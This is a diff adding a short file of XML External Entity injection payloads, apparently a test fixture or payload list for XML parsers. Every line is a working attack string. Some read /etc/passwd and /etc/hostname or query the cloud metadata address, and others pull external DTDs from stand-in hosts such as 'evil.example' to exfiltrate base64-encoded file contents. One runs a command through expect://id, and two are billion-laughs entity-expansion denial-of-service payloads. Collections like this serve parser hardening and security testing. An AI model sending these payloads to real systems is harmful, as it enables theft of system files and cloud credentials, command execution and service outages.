@@ -1,0 +1,11 @@
+<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///etc/passwd">]><foo>&xxe;</foo>
+<!DOCTYPE foo [<!ENTITY xxe SYSTEM "http://169.254.169.254/latest/meta-data/">]><foo>&xxe;</foo>
+<!DOCTYPE foo [<!ENTITY % xxe SYSTEM "http://evil.example/x.dtd"> %xxe;]>
+<!DOCTYPE foo SYSTEM "http://evil.example/x.dtd"><foo/>
+<!DOCTYPE foo [<!ENTITY xxe PUBLIC "-//x//" "http://evil.example/x">]><foo>&xxe;</foo>
+<!DOCTYPE lolz [<!ENTITY lol "lol"><!ENTITY lol2 "&lol;&lol;&lol;"><!ENTITY lol3 "&lol2;&lol2;&lol2;">]><lolz>&lol3;</lolz>
+<foo xmlns:xi="http://www.w3.org/2001/XInclude"><xi:include parse="text" href="file:///etc/passwd"/></foo>
+<?xml version="1.0" encoding="UTF-8"?><!DOCTYPE r [<!ENTITY % file SYSTEM "php://filter/convert.base64-encode/resource=/etc/passwd"><!ENTITY % dtd SYSTEM "http://evil/e.dtd">%dtd;]><r/>
+<!DOCTYPE svg [<!ENTITY xxe SYSTEM "file:///etc/hostname">]><svg>&xxe;</svg>
+<!DOCTYPE x [<!ENTITY  xxe   SYSTEM  "expect://id">]><x>&xxe;</x>
+<!DOCTYPE data [<!ENTITY a0 "dos"><!ENTITY a1 "&a0;&a0;&a0;&a0;"><!ENTITY a2 "&a1;&a1;&a1;&a1;">]><data>&a2;</data>
